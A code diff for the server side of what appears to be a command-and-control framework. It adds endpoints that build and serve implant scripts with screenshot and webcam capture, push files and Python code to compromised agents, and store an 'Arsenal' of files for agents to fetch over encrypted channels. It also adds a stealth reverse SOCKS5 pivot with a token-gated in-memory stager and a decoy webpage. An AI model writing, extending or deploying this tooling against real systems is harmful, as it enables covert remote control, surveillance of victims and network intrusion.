@@ -1347,13 +1932,14 @@ def init_api_routes(app, socketio):
                 webcam_frequency=config['webcam_frequency'],
                 killdate_enabled=str(config['killdate_enabled']),
                 killdate=config['killdate'] if config['killdate_enabled'] else "",
+                file_logging=str(config['file_logging']),
                 aes_key=repr(CONFIG.aes_key),  # Keep as bytes object
                 aes_iv=repr(CONFIG.aes_iv),     # Keep as bytes object
                 random=random
             )
 
             # Apply obfuscation
-            agent_code = _obfuscate_code(agent_code)
+            #agent_code = _obfuscate_code(agent_code)
 
             agent_path = os.path.join(agents_dir, 'agent.py')
             with open(agent_path, 'w') as f:
@@ -1385,7 +1971,60 @@ def init_api_routes(app, socketio):
     #@login_required
     def download_agent():
         agents_dir = os.path.join(app.root_path, 'agents')
-        if not os.path.exists(os.path.join(agents_dir, 'agent.py')):
+        os.makedirs(agents_dir, exist_ok=True)
+        agent_path = os.path.join(agents_dir, 'agent.py')
+        template_path = os.path.join(app.root_path, 'templates', 'agent_template.py')
+
+        # Auto-rebuild agent.py from agent_template.py if missing or if template is newer
+        try:
+            need_rebuild = not os.path.exists(agent_path) or (
+                os.path.exists(template_path) and os.path.getmtime(template_path) > os.path.getmtime(agent_path)
+            )
+            if need_rebuild and os.path.exists(template_path):
+                conn = sqlite3.connect(CONFIG.database)
+                c = conn.cursor()
+                try:
+                    c.execute("ALTER TABLE agent_configurations ADD COLUMN file_logging INTEGER NOT NULL DEFAULT 0")
+                except sqlite3.OperationalError:
+                    pass
+                c.execute(
+                    """SELECT checkin_interval, server_url, take_screenshots, screenshot_frequency,
+                              take_webcam, webcam_frequency, killdate_enabled, killdate, file_logging
+                       FROM agent_configurations ORDER BY id DESC LIMIT 1"""
+                )
+                row = c.fetchone()
+                conn.close()
+                if row:
+                    checkin_interval, server_url, take_ss, ss_freq, take_wc, wc_freq, kd_en, kd_val, file_log = row
+                else:
+                    checkin_interval = 10
+                    server_url = request.url_root.rstrip('/')
+                    take_ss, ss_freq = 1, 10
+                    take_wc, wc_freq = 0, 10
+                    kd_en, kd_val = 0, ""
+                    file_log = 0
+                with open(template_path, 'r') as f:
+                    template = f.read()
+                agent_code = template.format(
+                    checkin_interval=checkin_interval,
+                    server_url=server_url,
+                    take_screenshots=str(bool(take_ss)),
+                    screenshot_frequency=ss_freq,
+                    take_webcam=str(bool(take_wc)),
+                    webcam_frequency=wc_freq,
+                    killdate_enabled=str(bool(kd_en)),
+                    killdate=(kd_val or "") if kd_en else "",
+                    file_logging=str(bool(file_log)),
+                    aes_key=repr(CONFIG.aes_key),
+                    aes_iv=repr(CONFIG.aes_iv),
+                    random=random,
+                )
+                with open(agent_path, 'w') as f:
+                    f.write(agent_code)
+        except Exception as err:
+            app.logger.error(f"Auto-rebuild of agent.py failed: {err}")
+
+        if not os.path.exists(agent_path):
             return jsonify({"status": "error", "message": "Agent file not found"}), 404
         return send_from_directory(agents_dir, 'agent.py', as_attachment=True)
     
@@ -1738,6 +2377,92 @@ def init_api_routes(app, socketio):
             if conn:
                 conn.close()
 
+    @app.route('/api/upload_file', methods=['POST'])
+    @login_required
+    def upload_file():
+        """Handle file upload to agent - creates a download task for the agent"""
+        conn = None
+        try:
+            data = request.get_json()
+            if not data:
+                return jsonify({"status": "error", "message": "No JSON data provided"}), 400
+            
+            # Validate required fields
+            required_fields = ['agent_id', 'filename', 'folder', 'data']
+            if not all(field in data for field in required_fields):
+                return jsonify({
+                    "status": "error",
+                    "message": f"Missing required fields: {required_fields}"
+                }), 400
+            
+            agent_id = data['agent_id']
+            filename = data['filename']
+            folder = data['folder']
+            file_data = data['data']
+            file_size = data.get('size', 0)
+            
+            # Validate file size (max 50MB for transfer)
+            max_size = 50 * 1024 * 1024  # 50MB
+            if file_size > max_size:
+                return jsonify({
+                    "status": "error",
+                    "message": f"File too large. Maximum size is {max_size // (1024*1024)}MB"
+                }), 400
+            
+            app.logger.info(f"Creating upload task for agent {agent_id}: {filename} to {folder}")
+            
+            # Create task data for the agent
+            task_data = {
+                'filename': filename,
+                'folder': folder,
+                'data': file_data
+            }
+            
+            conn = sqlite3.connect(CONFIG.database)
+            c = conn.cursor()
+            
+            # Insert the download task
+            c.execute("INSERT INTO tasks VALUES (?, ?, ?, ?, ?, ?, ?)",
+                    (None, agent_id, 'download',
+                    json.dumps(task_data),
+                    'pending',
+                    datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z'),
+                    None))
+            
+            conn.commit()
+            task_id = c.lastrowid
+            conn.close()
+            
+            # Notify via websocket
+            socketio.emit('new_task', {
+                'task_id': task_id,
+                'agent_id': agent_id,
+                'task_type': 'download'
+            })
+            
+            app.logger.info(f"Upload task created successfully: Task ID {task_id}")
+            
+            return jsonify({
+                "status": "success",
+                "task_id": task_id,
+                "message": f"File upload task created for {filename} to {folder}"
+            })
+            
+        except Exception as e:
+            app.logger.error(f"Error creating upload task: {str(e)}")
+            if conn:
+                try:
+                    conn.rollback()
+                except:
+                    pass
+            return jsonify({
+                "status": "error",
+                "message": str(e)
+            }), 500
+        finally:
+            if conn:
+                conn.close()
+
     @app.route('/api/agent_terminated', methods=['POST'])
     def agent_terminated():
         conn = None
@@ -2066,7 +2791,6 @@ def init_api_routes(app, socketio):
             ip_range = data['ip_range'].strip()
             description = data.get('description', '').strip()
 
-            # Validate IP range
             try:
                 ipaddress.ip_network(ip_range, strict=False)
             except ValueError:
@@ -2075,7 +2799,6 @@ def init_api_routes(app, socketio):
             conn = sqlite3.connect(CONFIG.database)
             c = conn.cursor()
 
-            # Check if IP range already exists
             c.execute("SELECT id FROM ip_whitelist WHERE ip_range=?", (ip_range,))
             existing = c.fetchone()
             if existing:
@@ -2105,7 +2828,6 @@ def init_api_routes(app, socketio):
             description = data.get('description', '').strip()
 
             if ip_range:
-                # Validate IP range
                 try:
                     ipaddress.ip_network(ip_range, strict=False)
                 except ValueError:
@@ -2114,13 +2836,11 @@ def init_api_routes(app, socketio):
             conn = sqlite3.connect(CONFIG.database)
             c = conn.cursor()
 
-            # Check if entry exists
             c.execute("SELECT id FROM ip_whitelist WHERE id=?", (whitelist_id,))
             if not c.fetchone():
                 conn.close()
                 return jsonify({'status': 'error', 'message': 'Whitelist entry not found'}), 404
 
-            # Update
             enabled = data.get('enabled', True)
             if ip_range and description:
                 c.execute("UPDATE ip_whitelist SET ip_range=?, description=?, enabled=? WHERE id=?",
@@ -2166,7 +2886,6 @@ def init_api_routes(app, socketio):
             conn = sqlite3.connect(CONFIG.database)
             c = conn.cursor()
 
-            # Ensure table exists
             c.execute('''
                 CREATE TABLE IF NOT EXISTS blocked_logs (
                     id INTEGER PRIMARY KEY AUTOINCREMENT,
@@ -2201,7 +2920,6 @@ def init_api_routes(app, socketio):
             conn = sqlite3.connect(CONFIG.database)
             c = conn.cursor()
 
-            # Get the IP from the log
             c.execute("SELECT ip FROM blocked_logs WHERE id=?", (log_id,))
             row = c.fetchone()
             if not row:
@@ -2210,13 +2928,11 @@ def init_api_routes(app, socketio):
 
             ip = row[0]
 
-            # Check if already in whitelist
             c.execute("SELECT id FROM ip_whitelist WHERE ip_range=?", (ip,))
             if c.fetchone():
                 conn.close()
                 return jsonify({'status': 'error', 'message': 'IP already in whitelist'}), 400
 
-            # Add to whitelist
             c.execute("INSERT INTO ip_whitelist (ip_range, description, enabled) VALUES (?, ?, ?)",
                       (ip, f'Added from blocked log {log_id}', 1))
             conn.commit()
@@ -2234,14 +2950,10 @@ def init_api_routes(app, socketio):
         try:
             conn = sqlite3.connect(CONFIG.database)
             c = conn.cursor()
-
-            # Deactivate default allow all ranges
             c.execute("UPDATE ip_whitelist SET enabled=0 WHERE ip_range IN (?, ?) AND description LIKE 'Default allow all%'",
                       ("0.0.0.0/0", "::/0"))
-
             conn.commit()
             conn.close()
-
             return jsonify({'status': 'success', 'message': 'Default subnets deactivated'})
         except Exception as e:
             app.logger.error(f"Error deactivating default subnets: {str(e)}")
@@ -2253,57 +2965,383 @@ def init_api_routes(app, socketio):
         try:
             conn = sqlite3.connect(CONFIG.database)
             c = conn.cursor()
-
-            # Reactivate default allow all ranges
             c.execute("UPDATE ip_whitelist SET enabled=1 WHERE ip_range IN (?, ?) AND description LIKE 'Default allow all%'",
                       ("0.0.0.0/0", "::/0"))
-
             conn.commit()
             conn.close()
-
             return jsonify({'status': 'success', 'message': 'Default subnets reactivated'})
         except Exception as e:
             app.logger.error(f"Error reactivating default subnets: {str(e)}")
             return jsonify({'status': 'error', 'message': str(e)}), 500
 
-    @app.route('/api/settings', methods=['GET'])
+    @app.route('/api/settings', methods=['GET', 'POST'])
     @login_required
-    def get_settings():
+    def manage_settings():
         try:
             conn = sqlite3.connect(CONFIG.database)
             c = conn.cursor()
-
-            c.execute("SELECT key, value FROM settings")
-            rows = c.fetchall()
-            settings = {row[0]: row[1] for row in rows}
-
-            conn.close()
-
-            return jsonify({'status': 'success', 'settings': settings})
+            if request.method == 'POST':
+                data = request.get_json() or {}
+                for k, v in data.items():
+                    c.execute("INSERT OR REPLACE INTO settings (key, value) VALUES (?, ?)", (k, str(v)))
+                conn.commit()
+                conn.close()
+                return jsonify({'status': 'success', 'message': 'Settings updated'})
+            else:
+                c.execute("SELECT key, value FROM settings")
+                settings = {row[0]: row[1] for row in c.fetchall()}
+                conn.close()
+                return jsonify({'status': 'success', 'settings': settings})
         except Exception as e:
-            app.logger.error(f"Error getting settings: {str(e)}")
             return jsonify({'status': 'error', 'message': str(e)}), 500
 
-    @app.route('/api/settings', methods=['POST'])
+    @app.route('/api/arsenal/upload', methods=['POST'])
     @login_required
-    def update_settings():
-        try:
-            data = request.get_json()
-            if not data:
-                return jsonify({'status': 'error', 'message': 'No data provided'}), 400
+    def upload_arsenal():
+        if 'file' not in request.files:
+            return jsonify({'status': 'error', 'message': 'No file provided'}), 400
 
+        file = request.files['file']
+        if not file.filename:
+            return jsonify({'status': 'error', 'message': 'No file selected'}), 400
+
+        safe_name = secure_filename(file.filename)
+        if not safe_name:
+            return jsonify({'status': 'error', 'message': 'Invalid filename'}), 400
+
+        arsenal_dir = os.path.join(CONFIG.upload_folder, 'arsenal')
+        os.makedirs(arsenal_dir, exist_ok=True)
+        file.save(os.path.join(arsenal_dir, safe_name))
+        return jsonify({'status': 'success'})
+
+    @app.route('/api/arsenal/delete/<string:filename>', methods=['DELETE'])
+    @login_required
+    def delete_arsenal(filename):
+        safe_name = secure_filename(filename)
+        arsenal_dir = os.path.join(CONFIG.upload_folder, 'arsenal')
+        file_path = os.path.join(arsenal_dir, safe_name)
+        if safe_name and os.path.isfile(file_path):
+            os.remove(file_path)
+            return jsonify({'status': 'success'})
+        return jsonify({'status': 'error', 'message': 'File not found'}), 404
+
+    @app.route('/api/arsenal/download/<string:filename>')
+    @login_required
+    def download_arsenal_file(filename):
+        safe_name = secure_filename(filename)
+        arsenal_dir = os.path.join(CONFIG.upload_folder, 'arsenal')
+        return send_from_directory(arsenal_dir, safe_name, as_attachment=True)
+
+    @app.route('/api/arsenal/list', methods=['GET'])
+    @login_required
+    def list_arsenal():
+        arsenal_dir = os.path.join(CONFIG.upload_folder, 'arsenal')
+        os.makedirs(arsenal_dir, exist_ok=True)
+        files = [f for f in os.listdir(arsenal_dir) if os.path.isfile(os.path.join(arsenal_dir, f))]
+        return jsonify({'status': 'success', 'files': files})
+
+    @app.route('/api/arsenal/read/<string:filename>', methods=['GET'])
+    @login_required
+    def read_arsenal_script(filename):
+        safe_name = secure_filename(filename)
+        if not safe_name:
+            return jsonify({'status': 'error', 'message': 'Invalid filename'}), 400
+        arsenal_dir = os.path.realpath(os.path.join(CONFIG.upload_folder, 'arsenal'))
+        file_path = os.path.realpath(os.path.join(arsenal_dir, safe_name))
+        if not file_path.startswith(arsenal_dir + os.sep) or not os.path.isfile(file_path):
+            return jsonify({'status': 'error', 'message': 'File not found in Arsenal'}), 404
+        try:
+            with open(file_path, 'r', encoding='utf-8', errors='replace') as f:
+                content = f.read(2 * 1024 * 1024)  # Cap at 2MB for script preview/execution
+            return jsonify({'status': 'success', 'filename': safe_name, 'content': content})
+        except Exception as e:
+            return jsonify({'status': 'error', 'message': str(e)}), 500
+
+    @app.route('/api/arsenal/agent_fetch', methods=['POST'])
+    def agent_fetch_arsenal_file():
+        """Encrypted endpoint allowing running agent scripts to fetch files on-demand from Operator Arsenal."""
+        try:
+            if not request.data:
+                return Response(SecureComms.encrypt({'status': 'error', 'message': 'No encrypted payload provided'}), status=400, mimetype='application/octet-stream')
+            req_data = SecureComms.decrypt(request.data)
+            if not isinstance(req_data, dict):
+                return Response(SecureComms.encrypt({'status': 'error', 'message': 'Invalid request format'}), status=400, mimetype='application/octet-stream')
+
+            raw_filename = (req_data.get('filename') or '').strip()
+            safe_name = secure_filename(raw_filename)
+            if not safe_name:
+                return Response(SecureComms.encrypt({'status': 'error', 'message': 'Invalid filename'}), status=400, mimetype='application/octet-stream')
+
+            arsenal_dir = os.path.realpath(os.path.join(CONFIG.upload_folder, 'arsenal'))
+            file_path = os.path.realpath(os.path.join(arsenal_dir, safe_name))
+            if not file_path.startswith(arsenal_dir + os.sep) or not os.path.isfile(file_path):
+                return Response(SecureComms.encrypt({'status': 'error', 'message': f"File '{safe_name}' not found in Arsenal"}), status=404, mimetype='application/octet-stream')
+
+            with open(file_path, 'rb') as f:
+                encoded_bytes = base64.b64encode(f.read()).decode('ascii')
+
+            return Response(
+                SecureComms.encrypt({
+                    'status': 'success',
+                    'filename': safe_name,
+                    'data': encoded_bytes
+                }),
+                status=200,
+                mimetype='application/octet-stream'
+            )
+        except Exception as e:
+            app.logger.error(f"Arsenal agent_fetch error: {str(e)}")
+            return Response(SecureComms.encrypt({'status': 'error', 'message': 'Fetch failed'}), status=500, mimetype='application/octet-stream')
+
+    # ================================================================
+    # VaporLink Stealth SOCKS5 Pivot API Endpoints
+    # ================================================================
+    from glycon.vaporlink import VAPORLINK_MANAGER
+    import hmac
+
+    @app.route('/api/vaporlink/stage', methods=['GET'])
+    def vaporlink_http_stage():
+        client_ip = request.headers.get('X-Forwarded-For', request.remote_addr)
+        if client_ip and ',' in client_ip:
+            client_ip = client_ip.split(',')[0].strip()
+
+        if VAPORLINK_MANAGER.is_ip_banned(client_ip):
+            return abort(403)
+
+        client_token = request.headers.get('X-Vapor-Token', '')
+        auth_token = VAPORLINK_MANAGER.config.get('conn_token', '')
+        if not client_token or not auth_token or not hmac.compare_digest(client_token, auth_token):
+            VAPORLINK_MANAGER.failed_attempts[client_ip] = VAPORLINK_MANAGER.failed_attempts.get(client_ip, 0) + 1
+            if VAPORLINK_MANAGER.failed_attempts[client_ip] >= 3:
+                VAPORLINK_MANAGER.ban_ip(client_ip, "Auto-ban: 3 failed stager token attempts")
+            return abort(404)
+
+        VAPORLINK_MANAGER.failed_attempts[client_ip] = 0
+        insecure = request.headers.get('X-Vapor-SSL', '0') == '0'
+        body = VAPORLINK_MANAGER.build_agent_script(insecure=insecure)
+        VAPORLINK_MANAGER.log("STAGER", f"Delivered in-memory payload via C2 /api/vaporlink/stage to {client_ip}")
+        return app.response_class(body, mimetype='text/plain', headers={'Cache-Control': 'no-store'})
+
+    @app.route('/api/vaporlink/status', methods=['GET'])
+    @login_required
+    def vaporlink_status():
+        insecure = request.args.get('insecure', '1') != '0'
+        return jsonify({
+            'status': 'success',
+            'data': VAPORLINK_MANAGER.get_status(insecure_preview=insecure)
+        })
+
+    @app.route('/api/vaporlink/config', methods=['POST'])
+    @login_required
+    def vaporlink_update_config():
+        try:
+            data = request.get_json() or {}
+            updates = {}
+
+            if 'ws_link' in data and data['ws_link']:
+                clean_link = str(data['ws_link']).strip()
+                for prefix in ('https://', 'http://', 'wss://', 'ws://'):
+                    if clean_link.startswith(prefix):
+                        clean_link = clean_link[len(prefix):]
+                updates['ws_link'] = clean_link
+
+            if 'ws_link_custom' in data:
+                updates['ws_link_custom'] = 'on' if bool(data['ws_link_custom']) else 'off'
+
+            if 'public_tls' in data:
+                updates['public_tls'] = 'on' if bool(data['public_tls']) else 'off'
+
+            if 'ws_ip' in data and data['ws_ip']:
+                updates['ws_ip'] = str(data['ws_ip']).strip()
+
+            if 'ws_port' in data:
+                ws_port = int(data['ws_port'])
+                if not (1 <= ws_port <= 65535):
+                    return jsonify({'status': 'error', 'message': 'Invalid WS port (1-65535)'}), 400
+                updates['ws_port'] = str(ws_port)
+
+            if 'socks_ip' in data and data['socks_ip']:
+                updates['socks_ip'] = str(data['socks_ip']).strip()
+
+            if 'socks_port' in data:
+                socks_port = int(data['socks_port'])
+                if not (1 <= socks_port <= 65535):
+                    return jsonify({'status': 'error', 'message': 'Invalid SOCKS5 port (1-65535)'}), 400
+                updates['socks_port'] = str(socks_port)
+
+            if 'web_server' in data:
+                updates['web_server'] = 'on' if bool(data['web_server']) else 'off'
+
+            if 'tls_enabled' in data:
+                updates['tls_enabled'] = 'on' if bool(data['tls_enabled']) else 'off'
+
+            if 'mode' in data:
+                if data['mode'] == 'standalone-https':
+                    updates['tls_enabled'] = 'on'
+                    updates['ws_ip'] = data.get('ws_ip', '0.0.0.0')
+                elif data['mode'] == 'proxy-mode':
+                    updates['tls_enabled'] = 'off'
+                    updates['ws_ip'] = data.get('ws_ip', '127.0.0.1')
+
+            VAPORLINK_MANAGER.save_config(updates)
+            VAPORLINK_MANAGER.restart_listeners()
+            return jsonify({
+                'status': 'success',
+                'message': 'VaporLink configuration updated and listeners reloaded',
+                'data': VAPORLINK_MANAGER.get_status(insecure_preview=True)
+            })
+        except Exception as e:
+            return jsonify({'status': 'error', 'message': str(e)}), 500
+
+    @app.route('/api/vaporlink/genkey', methods=['POST'])
+    @login_required
+    def vaporlink_genkey():
+        try:
+            VAPORLINK_MANAGER.rotate_keys()
+            return jsonify({
+                'status': 'success',
+                'message': 'Rotated 16-byte XOR key and 32-byte Connection Token',
+                'data': VAPORLINK_MANAGER.get_status(insecure_preview=True)
+            })
+        except Exception as e:
+            return jsonify({'status': 'error', 'message': str(e)}), 500
+
+    @app.route('/api/vaporlink/session/primary', methods=['POST'])
+    @login_required
+    def vaporlink_set_primary():
+        data = request.get_json() or {}
+        session_id = data.get('session_id', '').strip()
+        if not session_id:
+            return jsonify({'status': 'error', 'message': 'session_id is required'}), 400
+        if VAPORLINK_MANAGER.set_primary_session(session_id):
+            return jsonify({
+                'status': 'success',
+                'message': f'Primary SOCKS5 proxy routed to session {session_id}',
+                'data': VAPORLINK_MANAGER.get_status(insecure_preview=True)
+            })
+        return jsonify({'status': 'error', 'message': 'Session not found'}), 404
+
+    @app.route('/api/vaporlink/session/kick', methods=['POST'])
+    @login_required
+    def vaporlink_kick_session():
+        data = request.get_json() or {}
+        session_id = data.get('session_id', '').strip()
+        if not session_id:
+            return jsonify({'status': 'error', 'message': 'session_id is required'}), 400
+        if VAPORLINK_MANAGER.kick_session(session_id):
+            return jsonify({
+                'status': 'success',
+                'message': f'Terminated session {session_id}',
+                'data': VAPORLINK_MANAGER.get_status(insecure_preview=True)
+            })
+        return jsonify({'status': 'error', 'message': 'Session not found'}), 404
+
+    @app.route('/api/vaporlink/agent/<string:agent_id>/control', methods=['POST'])
+    @login_required
+    def vaporlink_agent_control(agent_id):
+        try:
+            data = request.get_json() or {}
+            action = data.get('action', 'start').lower()
+            if action not in ('start', 'stop'):
+                return jsonify({'status': 'error', 'message': 'Invalid action (use start or stop)'}), 400
+
+            if action == 'stop':
+                # Also immediately disconnect any active server-side session for this agent
+                for sid, sess in list(VAPORLINK_MANAGER.sessions.items()):
+                    if sess.agent_id == agent_id:
+                        VAPORLINK_MANAGER.kick_session(sid)
+
+            python_code = VAPORLINK_MANAGER.build_agent_memory_task(action=action, agent_id=agent_id)
             conn = sqlite3.connect(CONFIG.database)
             c = conn.cursor()
+            c.execute("SELECT hostname FROM agents WHERE id = ?", (agent_id,))
+            row = c.fetchone()
+            if not row:
+                conn.close()
+                return jsonify({'status': 'error', 'message': 'Agent not found'}), 404
+            hostname = row[0]
 
-            for key, value in data.items():
-                c.execute("INSERT OR REPLACE INTO settings (key, value) VALUES (?, ?)", (key, value))
-
+            c.execute(
+                '''INSERT INTO tasks (agent_id, task_type, task_data, status, created_at)
+                   VALUES (?, ?, ?, 'pending', ?)''',
+                (agent_id, 'execute_python', json.dumps({'code': python_code}), datetime.now().isoformat())
+            )
+            task_id = c.lastrowid
             conn.commit()
             conn.close()
 
-            return jsonify({'status': 'success', 'message': 'Settings updated successfully'})
+            VAPORLINK_MANAGER.log(
+                "INFO",
+                f"Queued VaporLink reverse SOCKS5 {action.upper()} task (#{task_id}) for agent {hostname} ({agent_id})"
+            )
+            return jsonify({
+                'status': 'success',
+                'task_id': task_id,
+                'message': f'Queued VaporLink SOCKS5 {action} task for {hostname}'
+            })
         except Exception as e:
-            app.logger.error(f"Error updating settings: {str(e)}")
             return jsonify({'status': 'error', 'message': str(e)}), 500
 
+    @app.route('/api/vaporlink/ban', methods=['POST'])
+    @login_required
+    def vaporlink_ban_ip():
+        data = request.get_json() or {}
+        ip = str(data.get('ip', '')).strip()
+        reason = str(data.get('reason', 'Manual operator ban')).strip()
+        if not ip:
+            return jsonify({'status': 'error', 'message': 'IP address is required'}), 400
+        try:
+            ipaddress.ip_address(ip)
+        except ValueError:
+            return jsonify({'status': 'error', 'message': 'Invalid IP address format'}), 400
 
+        VAPORLINK_MANAGER.ban_ip(ip, reason)
+        return jsonify({
+            'status': 'success',
+            'message': f'Banned IP {ip}',
+            'banned_ips': VAPORLINK_MANAGER.get_banned_ips()
+        })
+
+    @app.route('/api/vaporlink/ban/<path:ip>', methods=['DELETE'])
+    @login_required
+    def vaporlink_unban_ip(ip):
+        VAPORLINK_MANAGER.unban_ip(ip)
+        return jsonify({
+            'status': 'success',
+            'message': f'Allowed IP {ip}',
+            'banned_ips': VAPORLINK_MANAGER.get_banned_ips()
+        })
+
+    @app.route('/api/vaporlink/logs/clear', methods=['POST'])
+    @login_required
+    def vaporlink_clear_logs():
+        VAPORLINK_MANAGER.logs.clear()
+        VAPORLINK_MANAGER.log("INFO", "Log console cleared by operator.")
+        return jsonify({'status': 'success'})
+
+    @app.route('/vaporlink/decoy', methods=['GET'])
+    def vaporlink_decoy_page():
+        if not VAPORLINK_MANAGER.config.get('web_server', True):
+            return abort(404)
+        html = VAPORLINK_MANAGER.get_decoy_html()
+        return app.response_class(html, mimetype='text/html')
+
+    @app.route('/api/vaporlink/decoy', methods=['GET', 'POST'])
+    @login_required
+    def vaporlink_decoy_config():
+        if request.method == 'GET':
+            return jsonify({
+                'status': 'success',
+                'html': VAPORLINK_MANAGER.get_decoy_html()
+            })
+        data = request.get_json() or {}
+        reset_default = bool(data.get('reset', False))
+        html_content = str(data.get('html', ''))
+        updated = VAPORLINK_MANAGER.save_decoy_html(html_content, reset_default=reset_default)
+        return jsonify({
+            'status': 'success',
+            'message': 'Decoy webpage reset to default' if reset_default else 'Decoy webpage saved',
+            'html': updated
+        })
+
+    return app
